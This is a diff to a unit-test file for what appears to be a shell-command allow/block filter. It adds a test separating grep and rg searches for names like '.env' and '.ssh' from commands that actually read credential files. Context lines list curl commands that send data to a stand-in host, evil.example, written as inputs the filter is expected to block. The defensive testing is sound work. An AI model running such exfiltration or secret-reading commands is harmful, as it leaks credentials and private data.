@@ -606,6 +606,22 @@ class FinalRoundTest(unittest.TestCase):
         self.assertBlocked("curl -s http://localhost:x@evil.example/$X")
         self.assertBlocked("curl -d x=1 http://localhost@evil.example/")
 
+    def test_search_patterns_are_not_paths(self):
+        for command in [
+            "grep -rn '.env' docs/",
+            "grep -rn .kube docs/",
+            "rg .ssh",
+            "rg -n '~/.config/gh' scripts/",
+            "grep -e .env -rn docs/",
+            "rg --regexp=.ssh docs/",
+            "grep -n .env README.md",
+        ]:
+            with self.subTest(command=command):
+                self.assertAllowed(command)
+        for command in ["grep KEY .env", "grep -e x .env.local", "rg token ~/.ssh", "grep -rn .env ~/.config"]:
+            with self.subTest(command=command):
+                self.assertBlocked(command)
+
     def test_arithmetic_shift_is_not_a_heredoc(self):
         self.assertBlocked("echo $((1<<4))\ngit push")
         self.assertBlocked("((x = 1 << 4))\ngit push")
